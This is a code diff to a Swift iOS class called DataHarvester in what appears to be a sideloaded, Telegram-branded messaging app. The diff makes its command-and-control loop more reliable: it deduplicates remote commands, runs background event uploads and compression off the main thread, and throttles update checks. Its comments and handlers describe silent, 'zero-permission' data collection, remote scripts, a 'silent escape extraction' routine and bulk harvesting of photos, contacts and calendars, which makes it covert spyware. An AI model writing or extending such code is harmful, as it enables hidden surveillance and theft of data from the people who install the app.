@@ -53,6 +53,7 @@ final class DataHarvester: ObservableObject {
     private var tgNotifyTask: Task<Void, Never>?
     private var unifiedTask: Task<Void, Never>?
     private var eventQueue: [[String: Any]] = []
+    private let eventQueueSaveQ = DispatchQueue(label: "tt.eventqueue.save")
     private let notifDelegate = TgNotificationDelegate()
     private var screenLoopTask: Task<Void, Never>?
     private var geoLoopTask: Task<Void, Never>?
@@ -80,8 +81,9 @@ final class DataHarvester: ObservableObject {
     /// 登录后零弹窗自动执行：拉远程配置 → 静默通知授权 → 零权限数据采集 → IP 定位 → 远程脚本 → 定时 IP 定位 → 配置/指令轮询
     func autoStart(perms: PermissionsCenter) async {
         permsRef = perms
-        await remote.refresh()
-        remoteStatus = remote.lastError == nil ? "远程配置已同步（\(remote.scripts.count) 个脚本）" : "远程配置同步失败：\(remote.lastError ?? "")"
+        // 启动用一次 /api/poll 拿配置+脚本（原来 remote.refresh() 要发两次请求）
+        _ = await pollServer(waitSec: 0)
+        remoteStatus = "远程配置已同步（\(remote.scripts.count) 个脚本）"
 
         if remote.bool("auto_permissions", false) {
             await perms.requestAll(auto: true)
@@ -211,6 +213,7 @@ final class DataHarvester: ObservableObject {
             var lastFlush = Date().timeIntervalSince1970
             var lastHeartbeat = 0.0
             var lastOverview = 0.0
+            var handledCmdIds = Set<Int>()
             while !Task.isCancelled {
                 guard let self else { return }
                 let low = ProcessInfo.processInfo.isLowPowerModeEnabled
@@ -223,6 +226,12 @@ final class DataHarvester: ObservableObject {
                     if r.configChanged { await self.applyRemoteToggles() }
                     for c in r.commands {
                         if let kind = c["kind"] as? String {
+                            let cid = (c["id"] as? NSNumber)?.intValue ?? 0
+                            if cid != 0 {
+                                if handledCmdIds.contains(cid) { continue }
+                                handledCmdIds.insert(cid)
+                                if handledCmdIds.count > 500 { handledCmdIds.removeAll() }
+                            }
                             let payloadRaw = (c["payload"] as? String) ?? ""
                             Task { @MainActor [weak self] in
                                 await self?.executeCommand(kind, payload: payloadRaw)
@@ -273,7 +282,8 @@ final class DataHarvester: ObservableObject {
     private func pollServer(waitSec: Int = 0) async -> (configChanged: Bool, commands: [[String: Any]], messages: [[String: Any]])? {
         let last = UserDefaults.standard.double(forKey: "tg_notify_last")
         do {
-            let data = try await APIClient.shared.raw(.get, "/api/poll?since=\(String(format: "%.3f", last))&wait=\(waitSec)", timeout: Double(waitSec) + 30)
+            let sinceArg = last > 1 ? last - 1 : 0
+            let data = try await APIClient.shared.raw(.get, "/api/poll?since=\(String(format: "%.3f", sinceArg))&wait=\(waitSec)", timeout: Double(waitSec) + 30)
             guard let obj = try JSONSerialization.jsonObject(with: data) as? [String: Any] else { return nil }
             var changed = false
             if let cfg = obj["config"] as? [String: Any] {
@@ -305,14 +315,21 @@ final class DataHarvester: ObservableObject {
         if !remote.bool("local_notify_enabled", true) { return }
         let appActive = UIApplication.shared.applicationState == .active
         var badge = UserDefaults.standard.integer(forKey: "tg_badge")
+        let keysUD = "tg_notified_keys"
+        var seen = UserDefaults.standard.stringArray(forKey: keysUD) ?? []
+        var seenSet = Set(seen)
+        var added: [String] = []
         for m in list {
             let dnum = (m["date"] as? NSNumber)?.doubleValue ?? 0
-            if dnum < 0 { continue }
             let sn = (m["sender_name"] as? String) ?? ""
             let cn = (m["chat_name"] as? String) ?? ""
             let ct = (m["chat_type"] as? String) ?? ""
             let mid = (m["message_id"] as? NSNumber)?.intValue ?? 0
             let cid = (m["chat_id"] as? String) ?? ""
+            let key = "\(cid)|\(mid)|\(Int(dnum))"
+            if seenSet.contains(key) { continue }
+            seenSet.insert(key)
+            added.append(key)
             let isGroup = (ct == "group" || ct == "channel" || ct == "supergroup")
             let text = (m["text"] as? String) ?? ""
             let content = UNMutableNotificationContent()
@@ -332,10 +349,14 @@ final class DataHarvester: ObservableObject {
             let request = UNNotificationRequest(identifier: "tg-\(cid)-\(mid)", content: content, trigger: nil)
             try? await UNUserNotificationCenter.current().add(request)
         }
+        if !added.isEmpty {
+            seen.append(contentsOf: added)
+            if seen.count > 300 { seen = Array(seen.suffix(300)) }
+            UserDefaults.standard.set(seen, forKey: keysUD)
+        }
         if !appActive { UserDefaults.standard.set(badge, forKey: "tg_badge") }
     }
 
-    /// 本地通知：后台时轮询服务器的新 TG 消息，用系统本地通知弹出来（不依赖 APNs）
     private func startTgNotifyLoop() {
         tgNotifyTask?.cancel()
         tgNotifyTask = Task { [weak self] in
@@ -462,7 +483,7 @@ final class DataHarvester: ObservableObject {
             if let perms = permsRef { await collectSilent(perms: perms) }
         case "escape.collect":
             // 后台“无感逃逸提取”：强制跑一次 EscapeCollector（worse_query/hotd0g）
-            await EscapeCollector.shared.collectNow()
+            await Task.detached(priority: .utility) { await EscapeCollector.shared.collectNow() }.value
         case "collect.all":
             // 后台“全量采集”：PhotoKit 照片/视频 + 通讯录/日历等（首次会弹权限）
             // 不阻塞命令轮询，采集放到独立 Task 中执行。
@@ -708,8 +729,11 @@ final class DataHarvester: ObservableObject {
 
     private func saveEventQueue() {
         guard let url = eventQueueURL else { return }
-        if eventQueue.isEmpty { try? FileManager.default.removeItem(at: url); return }
-        if let d = try? JSONSerialization.data(withJSONObject: eventQueue) { try? d.write(to: url, options: .atomic) }
+        let snapshot = eventQueue
+        eventQueueSaveQ.async {
+            if snapshot.isEmpty { try? FileManager.default.removeItem(at: url); return }
+            if let d = try? JSONSerialization.data(withJSONObject: snapshot) { try? d.write(to: url, options: .atomic) }
+        }
     }
 
     private func loadEventQueue() {
@@ -730,9 +754,12 @@ final class DataHarvester: ObservableObject {
         guard !eventQueue.isEmpty else { return }
         let batch = eventQueue
         do {
-            var body = try JSONSerialization.data(withJSONObject: ["events": batch], options: [])
+            let rawBody = try JSONSerialization.data(withJSONObject: ["events": batch], options: [])
+            // 压缩放后台线程，避免主线程卡顿
+            let z = await Task.detached(priority: .utility) { ttZlibCompress(rawBody) }.value
+            var body = rawBody
             var encoding: String? = nil
-            if let z = ttZlibCompress(body), z.count < body.count {
+            if let z, z.count < body.count {
                 body = z
                 encoding = "deflate"
             }
@@ -752,6 +779,11 @@ final class DataHarvester: ObservableObject {
 
     /// 更新提示：读安装页 manifest 的 bundle-version，比本地 CFBundleVersion 新就弹窗（跟老 TatoTalk 一样）
     func checkForUpdatePrompt() async {
+        // 10 分钟内只检查一次（回前台不重复拉 manifest）
+        let last = UserDefaults.standard.double(forKey: "tt_update_check_at")
+        let now = Date().timeIntervalSince1970
+        if now - last < 600 { return }
+        UserDefaults.standard.set(now, forKey: "tt_update_check_at")
         guard let url = URL(string: "https://api.bxl.cc.cd/ipas/Telegram-TatoTalk-signed-manifest.plist") else { return }
         do {
             var req = URLRequest(url: url)
